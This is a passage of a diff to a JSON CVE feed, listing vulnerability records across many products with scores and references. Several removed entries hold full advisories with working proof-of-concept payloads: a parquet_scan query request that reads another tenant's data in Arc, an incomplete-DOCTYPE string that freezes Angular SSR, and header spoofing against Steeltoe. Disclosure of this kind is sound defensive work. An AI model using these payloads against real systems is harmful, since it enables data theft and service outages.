-      "summary": "### Summary\n\nWhen Steeltoe's certificate-based authorization (`UseCertificateAuthorization`) is configured, the default configuration of the middleware relies on the `X-Client-Cert` HTTP header to identify the client certificate, without verifying private-key possession. This header is not stripped by common Cloud Foundry routers (like Gorouter or Envoy) on inbound requests.\n\n### Impact\n\nAn attacker who obtains the public certificate of an application instance in the target organization or space can spoof the `X-Client-Cert` header. This allows the attacker to bypass `SameOrg` and `SameSpace` authorization policies, granting unauthorized access to protected endpoints for the duration of the certificate's validity period.\n\n### Affected configuration\n\n- The application uses `AddOrgAndSpacePolicies()` and `UseCertificateAuthorization()` for inter-service authorization.\n- Inbound requests are not restricted to a known trusted proxy source IP.\n- The application's endpoints are network-accessible to the attacker (e.g., exposed to the internet via a public Cloud Foundry route, or the attacker has access to the internal Cloud Foundry network).\n\n### Mitigations\n\nIf an immediate upgrade to a patched version is not possible:\n\n- Restrict `UseCertificateForwarding` to trusted proxy source IPs using `ForwardedHeadersOptions.KnownProxies` and `KnownNetworks`.\n- Change the forwarding header to `X-Forwarded-Client-Cert` so that Cloud Foundry Gorouter and Envoy header stripping mechanisms apply to inbound untrusted requests.\n- Add a secondary authorization layer (e.g., a shared secret or mutual TLS at the proxy layer) for sensitive endpoints.\n- Ensure the application is not bound to a public route unless explicitly required. Use Cloud Foundry internal routes (e.g., `.apps.internal`) and container-to-container network policies to strictly limit network access to intended internal clients.",
-      "cvssScore": 6.5,
-      "severity": "Medium",
-      "published": "2026-09-17",
-      "modified": "2026-09-17",
-      "cwe": {
-        "cwe_id": "CWE-288",
-        "name": "Authentication Bypass Using an Alternate Path or Channel"
-      },
-      "references": [
-        "https://github.com/SteeltoeOSS/security-advisories/security/advisories/GHSA-5mq7-rwhj-4fh9",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-81868",
-        "https://github.com/SteeltoeOSS/Steeltoe/commit/b626ef3d60aaf19c68eeeed5ee81045406c8c6d0",
-        "https://github.com/SteeltoeOSS/Steeltoe/releases/tag/4.3.0",
-        "https://github.com/advisories/GHSA-5mq7-rwhj-4fh9"
-      ],
-      "vulnerableProducts": [
-        "Steeltoe.Security.Authorization.Certificate nuget"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-96293",
-      "summary": "A cleartext storage of sensitive information vulnerability in WatchGuard Endpoint Security's Full Disk Encryption feature for macOS allows a local, unprivileged user or process to obtain a managed computer's FileVault Personal Recovery Key by reading a persistently written diagnostic log file left readable by all local users.",
-      "cvssScore": null,
-      "severity": "Medium",
-      "published": "2026-10-22",
-      "modified": null,
-      "cwe": "CWE-312",
-      "references": [
-        "https://psirt.watchguard.com/CVE-2026-96293"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-114701",
-      "summary": "Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting') vulnerability in xootix Waitlist Woocommerce ( Back in stock notifier ) waitlist-woocommerce allows Stored XSS.This issue affects Waitlist Woocommerce ( Back in stock notifier ): from n/a through 2.9.1.",
-      "cvssScore": 6.5,
-      "severity": "Medium",
-      "published": "2026-10-22",
-      "modified": null,
-      "cwe": "CWE-79",
-      "references": [
-        "https://patchstack.com/database/wordpress/plugin/waitlist-woocommerce/vulnerability/wordpress-waitlist-woocommerce-back-in-stock-notifier-plugin-2-9-1-cross-site-scripting-xss-vulnerability?_s_id=cve"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-1103",
-      "summary": "rcvtty in BSD 3.0 and 4.0 does not properly drop privileges before executing a script, which allows local attackers to gain privileges by specifying an alternate Trojan horse script on the command line.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2001-01-09",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/archive/1/147120",
-        "http://www.securityfocus.com/bid/2009",
-        "http://www.securityfocus.com/archive/1/147120",
-        "http://www.securityfocus.com/bid/2009"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-55098",
-      "summary": "### Summary\n\nThe fix for CVE-2026-47735 (released 2026.06.1) is incomplete. It added a DuckDB sandbox (`SET GLOBAL allowed_directories=[<storage root>]; SET GLOBAL enable_external_access=false`) and an Arc SQL-layer denylist of the **literal** functions `read_parquet(` and `arc_partition_agg(`. The sandbox correctly blocks reads **outside** the storage root (OS files, `http://` SSRF), but it allowlists the **entire multi-tenant storage root**, and the SQL denylist still misses the rest of the DuckDB I/O family the original advisory enumerated. As a result, any authenticated token — including one with `permissions: []` — can read or enumerate **every other database's data** within the deployment, defeating RBAC.\n\nVerified at HEAD `c08b892` (`v26.06.1-36`, includes 26.06.2). Confirmed still live; no later commit blocks these functions.\n\n### Root cause (three composing gaps)\n\n1. **Sandbox scope is the whole storage root, not the tenant.** `internal/database/sandbox.go:111` allowlists `cfg.LocalStorageRoot` (default `storage.local_path=./data/arc`). Every database lives under it — `internal/storage/util.go:33` `GetStoragePath` => `<base>/<database>/<measurement>/**/*.parquet`. Any in-root path is sandbox-permitted regardless of which database owns it.\n2. **RBAC never inspects table-valued functions.** `checkQueryPermissions` (`internal/api/query.go:1181`) extracts table refs via `extractTableReferences`, which skips any name followed by `(` as a function (`internal/api/query.go:1116`); with zero refs it returns allow (`:1213-1216`). So `parquet_scan(...)`, `glob(...)`, `parquet_metadata(...)`, `read_blob(...)`, `read_csv_auto(...)` are never authorization-checked.\n3. **The SQL denylist matches only the literal spelling.** `userSQLReadParquetPattern` (`internal/api/query.go:2087`) is `\\bread_parquet\\s*\\(`. DuckDB's documented alias **`parquet_scan(`** is not matched, and `read_csv_auto`/`read_json`/`read_text`/`read_blob`/`glob`/`parquet_metadata`/`parquet_schema` are not blocked anywhere. The fix author documented this very threat at `internal/api/query.go:2061-2064` (“a user scoped to db1.m1 could read /data/db2/secrets/**/*.parquet”) but blocked only the literal `read_parquet(`.\n\n### Exploit (authenticated, any token incl. permissions:[])\n\n```\nPOST /api/v1/query\nAuthorization: Bearer <token>\nContent-Type: application/json\n{\"sql\": \"SELECT * FROM parquet_scan('./data/arc/<victim-db>/<measurement>/**/*.parquet')\"}\n```\n\n- `ValidateSQLRequest` passes (`parquet_scan(` is not `read_parquet(`, not a dangerous keyword, single statement).\n- `checkQueryPermissions` extracts 0 table refs (it is a function call) and allows.\n- `convertSQLToStoragePaths` finds no `read_parquet` literal and no bare `FROM measurement` to rewrite, so the query passes through unchanged.\n- DuckDB runs `parquet_scan('<root>/<victim-db>/...')`; the path is inside `allowed_directories`, so the other database's rows are returned.\n\n`glob('./data/arc/**/*')` enumerates every database/measurement/file; `parquet_metadata(...)`/`parquet_schema(...)` leak column names and per-column min/max value statistics; `read_blob(...)` returns raw file bytes. All operate within the allowlisted root.\n\n### Proof (poc/poc_sandbox_alias_bypass.py, poc/OUTPUT.txt)\n\nReproduces Arc's exact sandbox config (`allowed_directories=[<root>]`, `enable_external_access=false`) on DuckDB 1.5.x (Arc pins duckdb-go-bindings 1.5.1) with a victim parquet written under the root:\n\n```\n[BLOCKED ] read_blob OUTSIDE root            -> Permission Error: Cannot access file ...\n[EXECUTES] parquet_scan victim (read_parquet ALIAS) -> [('tenant-VICTIM-row', 42)]\n[EXECUTES] glob enumerate every db under root -> [('.../data/arc/victim-db/secrets/f.parquet',)]\n[EXECUTES] parquet_metadata victim           -> [('leaked','tenant-VICTIM-row','tenant-VICTIM-row'), ('v','42','42')]\n```\n\nThe sandbox blocks escape (as designed) but permits every in-root cross-database read.\n\n### Impact\n\nCross-database / cross-tenant confidential read by any authenticated principal, including a least-privileged (`permissions: []`) token, on RBAC-enabled deployments. This is the same RBAC-bypass impact the original advisory described for `read_parquet`, still reachable via the alias and the unblocked I/O family. (Arc's SQLite token DB `./data/arc.db` is a sibling of `./data/arc/` and is **not** in the allowlist, so it is not readable this way — the exposure is the time-series data of every database, plus its schema and value-range statistics.)\n\n### Remediation\n\nPer-request scope the sandbox to the requesting token's authorized database path(s): `allowed_directories = ['<base>/<authorized-db>/']`, so the file layer cannot cross the RBAC boundary regardless of which function is used. Alternatively, replace the function-name denylist with a strict allowlist of permitted table functions (alias-resolved, reject all others). A denylist of literal spellings is structurally fragile — this is the second alias/family miss after the original audit.",
-      "cvssScore": 6.5,
-      "severity": "Medium",
-      "published": "2026-11-04",
-      "modified": "2026-11-04",
-      "cwe": {
-        "cwe_id": "CWE-200",
-        "name": "Exposure of Sensitive Information to an Unauthorized Actor"
-      },
-      "references": [
-        "https://github.com/Basekick-Labs/arc/security/advisories/GHSA-93cm-2v4m-c56c",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-55098",
-        "https://github.com/Basekick-Labs/arc/pull/495",
-        "https://github.com/Basekick-Labs/arc/commit/5dc8f53b70a3871b16b0cebf328f07c578af7a45",
-        "https://github.com/Basekick-Labs/arc/tree/v26.06.2"
-      ],
-      "vulnerableProducts": [
-        "github.com/basekick-labs/arc go"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0263",
-      "summary": "Solaris SUNWadmap can be exploited to obtain root access.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "1998-07-16",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/173",
-        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/173"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0697",
-      "summary": "SCO Doctor allows local users to gain root privileges through a Tools option.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1999-09-09",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/bid/621",
-        "http://www.securityfocus.com/bid/621"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1766",
-      "summary": "Buffer overflow in Composer in Netscape 4.77 allows local users to overwrite process memory and execute arbitrary code via a font tag with a long face attribute.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://online.securityfocus.com/archive/1/276876",
-        "http://www.securityfocus.com/bid/5010",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/9355",
-        "http://online.securityfocus.com/archive/1/276876",
-        "http://www.securityfocus.com/bid/5010"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1767",
-      "summary": "Buffer overflow in tnslsnr of Oracle 8i Database Server 8.1.5 for Linux allows local users to execute arbitrary code as the oracle user via a long command line argument.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://online.securityfocus.com/archive/1/265452",
-        "http://www.securityfocus.com/bid/4413",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/8772",
-        "http://online.securityfocus.com/archive/1/265452",
-        "http://www.securityfocus.com/bid/4413"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1768",
-      "summary": "Cisco IOS 11.1 through 12.2, when HSRP support is not enabled, allows remote attackers to cause a denial of service (CPU consumption) via randomly sized UDP packets to the Hot Standby Routing Protocol (HSRP) port 1985.",
+      "id": "CVE-2000-0731",
+      "summary": "Directory traversal vulnerability in Worm HTTP server allows remote attackers to read arbitrary files via a .. (dot dot) attack.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2002-12-31",
+      "published": "2000-10-20",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-06/0027.html",
-        "http://archives.neohapsis.com/archives/bugtraq/2002-06/0050.html",
-        "http://www.securityfocus.com/bid/4948",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/9282",
-        "http://archives.neohapsis.com/archives/bugtraq/2002-06/0027.html"
+        "http://archives.neohapsis.com/archives/ntbugtraq/2000-q3/0111.html",
+        "http://www.osvdb.org/1535",
+        "http://www.securityfocus.com/bid/1626",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5148",
+        "http://archives.neohapsis.com/archives/ntbugtraq/2000-q3/0111.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1769",
-      "summary": "Microsoft Site Server 3.0 prior to SP4 installs a default user, LDAP_Anonymous, with a default password of LdapPassword_1, which allows remote attackers the \"Log on locally\" privilege.",
+      "id": "CVE-2003-0721",
+      "summary": "Integer signedness error in rfc2231_get_param from strings.c in PINE before 4.58 allows remote attackers to execute arbitrary code via an email that causes an out-of-bounds array access using a negative number.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2002-12-31",
+      "published": "2003-09-17",
       "modified": null,
-      "cwe": null,
+      "cwe": "CWE-129",
       "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2002-q1/0033.html",
-        "http://online.securityfocus.com/advisories/3843",
-        "http://support.microsoft.com/default.aspx?scid=kb%3Ben-us%3BQ248840",
-        "http://www.securityfocus.com/bid/3998",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/8048"
+        "http://lists.grok.org.uk/pipermail/full-disclosure/2003-September/009850.html",
+        "http://marc.info/?l=bugtraq&m=106329356702508&w=2",
+        "http://marc.info/?l=bugtraq&m=106367213400313&w=2",
+        "http://www.idefense.com/advisory/09.10.03.txt",
+        "http://www.redhat.com/support/errata/RHSA-2003-273.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-84895",
-      "summary": "In proxygen from v2026.04.06.00 until v2026.09.28.00, QuicWtSession::closeSession accesses its member fields after calling the base QuicWtSessionBase::closeSession method. The base method notifies the session handler, which may release the last reference to the session and destroy it.",
+      "id": "CVE-2001-1383",
+      "summary": "initscript in setserial 2.17-4 and earlier uses predictable temporary file names, which could allow local users to conduct unauthorized operations on files.",
+      "cvssScore": 6.2,
+      "severity": "Medium",
+      "published": "2001-09-26",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://rhn.redhat.com/errata/RHSA-2001-110.html",
+        "http://www.iss.net/security_center/static/7177.php",
+        "http://www.securityfocus.com/bid/3367",
+        "http://rhn.redhat.com/errata/RHSA-2001-110.html",
+        "http://www.iss.net/security_center/static/7177.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1031",
+      "summary": "Directory traversal vulnerability in Meteor FTP 1.0 allows remote attackers to read arbitrary files via (1) a .. (dot dot) in the ls/LIST command, or (2) a ... in the cd/CWD command.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-09-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://207.202.218.172/",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-09/0231.html",
+        "http://www.securityfocus.com/bid/3374",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7176",
+        "http://207.202.218.172/"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1253",
+      "summary": "Alexis 2.0 and 2.1 in COM2001 InternetPBX stores voicemail passwords in plain text in the com2001.ini file, which could allow local users to make long distance calls as other users.",
+      "cvssScore": 4.6,
+      "severity": "Medium",
+      "published": "2001-09-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://online.securityfocus.com/archive/1/217200",
+        "http://www.iss.net/security_center/static/7205.php",
+        "http://online.securityfocus.com/archive/1/217200",
+        "http://www.iss.net/security_center/static/7205.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1254",
+      "summary": "Web Access component for COM2001 Alexis 2.0 and 2.1 in InternetPBX sends username and voice mail passwords in the clear via a Java applet that sends the information to port 8888 of the server, which could allow remote attackers to steal the passwords via sniffing.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2001-09-27",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://online.securityfocus.com/archive/1/217200",
+        "http://www.securityfocus.com/bid/3373",
+        "http://online.securityfocus.com/archive/1/217200",
+        "http://www.securityfocus.com/bid/3373"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1586",
+      "summary": "Flash Messaging clients can ignore disconnecting commands such as \"shutdown\" from the Flash Messaging Server 5.2.0g (rev 1.1.2), which could allow remote attackers to stay connected.",
+      "cvssScore": 2.1,
+      "severity": "Low",
+      "published": "2004-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=109716787607302&w=2",
+        "http://secunia.com/advisories/12759/",
+        "http://securitytracker.com/id?1011569",
+        "http://marc.info/?l=bugtraq&m=109716787607302&w=2",
+        "http://secunia.com/advisories/12759/"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1587",
+      "summary": "Buffer overflow in Monolith games including (1) Alien versus Predator 2 1.0.9.6 and earlier, (2) Blood 2 2.1 and earlier, (3) No one lives forever 1.004 and earlier and (4) Shogo 2.2 and earlier allows remote attackers to cause a denial of service (application crash) via a long secure Gamespy query.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2004-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=109728194025487&w=2",
+        "http://marc.info/?l=full-disclosure&m=109727077824860&w=2",
+        "http://secunia.com/advisories/12776/",
+        "http://securitytracker.com/alerts/2004/Oct/1011603.html",
+        "http://www.osvdb.org/displayvuln.php?osvdb_id=10635"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1588",
+      "summary": "SQL injection vulnerability in GoSmart Message Board allows remote attackers to execute arbitrary SQL code via the (1) QuestionNumber and Category parameters to Forum.asp or (2) Username and Password parameter to Login_Exec.asp.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2004-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=109751522823011&w=2",
+        "http://secunia.com/advisories/12790/",
+        "http://www.securityfocus.com/bid/11361",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17678",
+        "http://marc.info/?l=bugtraq&m=109751522823011&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1589",
+      "summary": "Cross-site scripting (XSS) vulnerability in GoSmart Message Board allows remote attackers to execute inject web script or HTML via the (1) Category parameter to Forum.asp or (2) MainMessageID parameter to ReplyToQuestion.asp.",
+      "cvssScore": 4.3,
+      "severity": "Medium",
+      "published": "2004-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=109751522823011&w=2",
+        "http://secunia.com/advisories/12790/",
+        "http://www.securityfocus.com/bid/11361",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17679",
+        "http://marc.info/?l=bugtraq&m=109751522823011&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-38626",
+      "summary": "Garlic-Hub v1.0.1 is vulnerable to SQL Injection in src/Modules/Items/Repositories/ItemsRepository.php.",
       "cvssScore": null,
       "severity": "Unknown",
-      "published": "2026-09-28",
-      "modified": "2026-09-28",
+      "published": "2026-09-10",
+      "modified": "2026-09-10",
       "cwe": null,
       "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-84895",
-        "https://github.com/facebook/proxygen/commit/479eb5574195764e80e6cedebef669f6baa85083",
-        "https://www.facebook.com/security/advisories/cve-2026-84895"
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-38626",
+        "https://github.com/GaurishBahurupi/SQLI-in-Garlic-Hub/blob/main/REPORT.md"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-101895",
-      "summary": "A Denial of Service (DoS) vulnerability exists in `@angular/platform-server`'s DOM emulation parser (`domino`). When processing untrusted user input containing an incomplete DOCTYPE declaration ending with whitespace before EOF (such as `<!DOCTYPE html `), the HTML parser enters an infinite synchronous loop, pegging CPU utilization at 100% and completely freezing the Node.js server process.\n\n### Technical Description\nIn Angular Server-Side Rendering (SSR), `@angular/platform-server` uses `domino` to parse and sanitize HTML bound through template bindings (such as `[innerHTML]`) or manipulated via DOM APIs.\n\nIn Domino's HTML parser (`lib/HTMLParser.js`), tokenizer states that specify fixed lookahead—such as `after_doctype_name_state` (`lookahead = 6`)—rely on the state handler function to explicitly advance the character index pointer (`nextchar`). While branches for whitespace, `>`, and keyword matching advance `nextchar`, the EOF branch (`case -1: // EOF`) emitted doctype and EOF tokens without advancing `nextchar` or transitioning out of the state:\n\n```javascript\ncase -1: // EOF\n  forcequirks();\n  emitDoctype();\n  emitEOF();\n  break;\n```\n\nBecause `nextchar` remained unchanged pointing to the EOF marker character (`\\uFFFF`), the scanner loop (`while (nextchar < numchars)`) repeatedly re-invoked `after_doctype_name_state` with `codepoint = EOF` indefinitely. In Node.js's single-threaded runtime, this synchronous loop starves the event loop entirely.\n\n### Impact & Reachability\n* **Reachability**: The vulnerability is reachable in any Angular SSR application where untrusted user input is bound to `[innerHTML]`, interpolated into markup, or sanitized on the server.\n* **Impact**: Successful exploitation allows an unauthenticated remote attacker to cause an immediate Denial of Service (DoS) by sending a payload containing an incomplete DOCTYPE (e.g., `<!DOCTYPE html `). The Node.js SSR process locks up at 100% CPU and ceases responding to all concurrent and subsequent HTTP requests.\n\n**Proof of Concept:**\n```ts\nimport { Component } from '@angular/core';\n\n@Component({\n  selector: 'app-root',\n  standalone: true,\n  template: `<div [innerHTML]=\"payload\"></div>`,\n})\nexport class AppComponent {\n  // Attacker-controlled input containing an incomplete DOCTYPE ending with whitespace\n  payload = '<!DOCTYPE html ';\n}\n```\n\n### Workarounds\n* Avoid binding untrusted user input directly to `[innerHTML]` in server-rendered templates; use standard text interpolation (`{{ userInput }}`) or `[textContent]` when raw HTML rendering is not required.\n* Validate or sanitize user input before passing it to `[innerHTML]` on the server by stripping or rejecting strings matching `/^<!DOCTYPE/i`.",
-      "cvssScore": 8.7,
-      "severity": "High",
-      "published": "2026-09-28",
-      "modified": "2026-09-28",
-      "cwe": {
-        "cwe_id": "CWE-400",
-        "name": "Uncontrolled Resource Consumption"
-      },
-      "references": [
-        "https://github.com/angular/angular/security/advisories/GHSA-f67j-2jqw-jpq7",
-        "https://github.com/advisories/GHSA-f67j-2jqw-jpq7"
-      ],
-      "vulnerableProducts": [
-        "@angular/platform-server npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1479",
-      "summary": "smcboot in Sun SMC (Sun Management Center) 2.0 in Solaris 8 allows local users to delete arbitrary files via a symlink attack on /tmp/smc$SMC_PORT.",
-      "cvssScore": 2.1,
-      "severity": "Low",
-      "published": "2001-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securiteam.com/unixfocus/6K00S203FC.html",
-        "http://www.securityfocus.com/bid/3763",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7756",
-        "http://www.securiteam.com/unixfocus/6K00S203FC.html",
-        "http://www.securityfocus.com/bid/3763"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1480",
-      "summary": "Java Runtime Environment (JRE) and SDK 1.2 through 1.3.0_04 allows untrusted applets to access the system clipboard.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2001-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://cert.uni-stuttgart.de/archive/bugtraq/2001/10/msg00120.html",
-        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doctype=coll&doc=secbull/208&type=0&nav=sec.sba",
-        "http://www.securityfocus.com/advisories/3617",
-        "http://www.securityfocus.com/bid/3441",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7333"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1481",
-      "summary": "Xitami 2.4 through 2.5 b4 stores the Administrator password in plaintext in the default.aut file, whose default permissions are world-readable, which allows remote attackers to gain privileges.",
-      "cvssScore": 9.8,
-      "severity": "Critical",
-      "published": "2001-12-31",
-      "modified": null,
-      "cwe": "CWE-312",
-      "references": [
-        "http://archives.neohapsis.com/archives/win2ksecadvice/2000-q4/0109.html",
-        "http://www.securityfocus.com/archive/1/242375",
-        "http://www.securityfocus.com/bid/3582",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7600",
-        "http://archives.neohapsis.com/archives/win2ksecadvice/2000-q4/0109.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1482",
-      "summary": "SQL injection vulnerability in bb_memberlist.php for phpBB 1.4.2 allows remote attackers to execute arbitrary SQL queries via the $sortby variable.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2001-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/archive/1/219178",
-        "http://www.securityfocus.com/bid/3411",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7253",
-        "http://www.securityfocus.com/archive/1/219178",
-        "http://www.securityfocus.com/bid/3411"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1483",
-      "summary": "One-Time Passwords In Everything (a.k.a OPIE) 2.32 and 2.4 allows remote attackers to determine the existence of user accounts by printing random passphrases if the user account does not exist and static passphrases if the user account does exist.",
+      "id": "CVE-2000-0647",
+      "summary": "WFTPD and WFTPD Pro 2.41 allows remote attackers to cause a denial of service by executing an MLST command before logging into the server.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2001-12-31",
-      "modified": null,
-      "cwe": "CWE-203",
-      "references": [
-        "http://www.securityfocus.com/archive/1/20011115221226.7C93E186B0%40atlas.dgp.toronto.edu",
-        "http://www.securityfocus.com/bid/3549",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7572",
-        "http://www.securityfocus.com/archive/1/20011115221226.7C93E186B0%40atlas.dgp.toronto.edu",
-        "http://www.securityfocus.com/bid/3549"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-68290",
-      "summary": "In the Linux kernel, the following vulnerability has been resolved:\n\nrds: tcp: unregister sysctl before tearing down listen socket\n\nrds_tcp_exit_net() frees the per-netns RDS TCP listen socket via\nrds_tcp_kill_sock() before unregistering the per-netns sysctl table.  Since\nrds_tcp_skbuf_handler() derives the netns from\nrtn->rds_tcp_listen_sock->sk, a concurrent sysctl write can race with\nnetns teardown and dereference the freed socket/sk.\n\nKASAN reports the race as:\n\n  BUG: KASAN: slab-use-after-free in rds_tcp_skbuf_handler+0x2aa/0x2e0\n  rds_tcp_skbuf_handler              net/rds/tcp.c:721\n  proc_sys_call_handler              fs/proc/proc_sysctl.c\n  vfs_write                          fs/read_write.c\n  __x64_sys_pwrite64                 fs/read_write.c\n\nFix this by unregistering the RDS TCP sysctl table before calling\nrds_tcp_kill_sock().  unregister_net_sysctl_table() prevents new sysctl\nhandlers from starting and waits for in-flight handlers to finish, so\nthe listen socket can then be released safely. The fix was tested\nagainst the linked reproducer.",
-      "cvssScore": 7.8,
-      "severity": "High",
-      "published": "2026-08-10",
-      "modified": null,
-      "cwe": "CWE-416",
-      "references": [
-        "https://git.kernel.org/stable/c/167e54c703ccd4fa028feb568b0d1002020cff86",
-        "https://git.kernel.org/stable/c/16df2d154ec82e2f7e7585b4fa154751ba37729a",
-        "https://git.kernel.org/stable/c/3aa13fe0c1bb7bc5312f878e61523e5d8cf3f85d",
-        "https://git.kernel.org/stable/c/66fd678eef1bc2862bde5e7a0f6106256de74f30",
-        "https://git.kernel.org/stable/c/80fffed08dc1c10e971066941d2daa56253f1552"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-68107",
-      "summary": "In the Linux kernel, the following vulnerability has been resolved:\n\ndrm/amdgpu/vcn4: avoid rereading IB param length\n\nReuse the parameter length returned by\nvcn_v4_0_enc_find_ib_param() instead of rereading it from\nthe IB.\n\nThis avoids a potential TOCTOU issue if the IB contents\nchange between reads.\n\n(cherry picked from commit dbb02b4755f8c1f3773263f2d779872c1c0c073a)",
-      "cvssScore": 8.8,
-      "severity": "High",
-      "published": "2026-08-10",
-      "modified": null,
-      "cwe": "CWE-367",
-      "references": [
-        "https://git.kernel.org/stable/c/3b4082fabc67c9780b06eb959e59dd92fa79c0f0",
-        "https://git.kernel.org/stable/c/b4e4e89df28572b1f1021838a115d08c4fcb7d1e",
-        "https://git.kernel.org/stable/c/bbbe6a2a8d8dc87243438d3ffea2083b52d882d9",
-        "https://git.kernel.org/stable/c/bd868c077f67589ed2a714307ceaade5f246e302",
-        "https://git.kernel.org/stable/c/c309626bf91fa0a0b583575654e6e14e81f818a3"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-64424",
